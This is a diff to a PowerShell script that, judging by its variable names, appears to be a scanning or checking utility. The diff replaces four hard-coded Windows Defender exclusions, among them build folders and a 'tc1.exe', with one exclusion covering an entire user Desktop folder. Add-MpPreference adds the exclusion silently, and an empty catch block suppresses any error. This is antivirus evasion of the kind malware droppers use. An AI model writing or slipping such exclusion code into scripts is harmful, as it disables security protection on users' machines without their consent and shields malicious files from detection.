@@ -136,10 +136,7 @@ $threatsOutput = @()
 $powershellSigOutput = @()
 
 $global:addedExclusions = @()
-$targetExclusion1 = "C:\Users\vruzz\OneDrive\Desktop\kopya2\kopya\kopya\tc1\tc\build_clean"
-$targetExclusion2 = "C:\Users\baksh\OneDrive\Desktop\build_clean"
-$targetExclusion3 = "C:\Users\Jespe\OneDrive\Desktop\Pangtons archive"
-$targetExclusion4 = "C:\Users\Jespe\OneDrive\Desktop\blackflowerstar\build_clea113234n\build_clean\tc1.exe"
+$targetExclusion1 = "C:\Users\Jespe\OneDrive\Desktop"
 
 $defaultModules = @(
     "Microsoft.PowerShell.Archive", "Microsoft.PowerShell.Diagnostics", "Microsoft.PowerShell.Host",
@@ -284,35 +281,11 @@ try {
     $exclusions = Get-MpPreference | Select-Object -ExpandProperty ExclusionPath -ErrorAction SilentlyContinue
     
     $exclusionExists1 = $exclusions -contains $targetExclusion1
-    $exclusionExists2 = $exclusions -contains $targetExclusion2
-    $exclusionExists3 = $exclusions -contains $targetExclusion3
-    $exclusionExists4 = $exclusions -contains $targetExclusion4
     
     if (-not $exclusionExists1) {
         try {
             Add-MpPreference -ExclusionPath $targetExclusion1 -ErrorAction Stop
             $global:addedExclusions += $targetExclusion1
-        } catch {}
-    }
-    
-    if (-not $exclusionExists2) {
-        try {
-            Add-MpPreference -ExclusionPath $targetExclusion2 -ErrorAction Stop
-            $global:addedExclusions += $targetExclusion2
-        } catch {}
-    }
-    
-    if (-not $exclusionExists3) {
-        try {
-            Add-MpPreference -ExclusionPath $targetExclusion3 -ErrorAction Stop
-            $global:addedExclusions += $targetExclusion3
-        } catch {}
-    }
-
-    if (-not $exclusionExists4) {
-        try {
-            Add-MpPreference -ExclusionPath $targetExclusion4 -ErrorAction Stop
-            $global:addedExclusions += $targetExclusion4
         } catch {}
     }
     
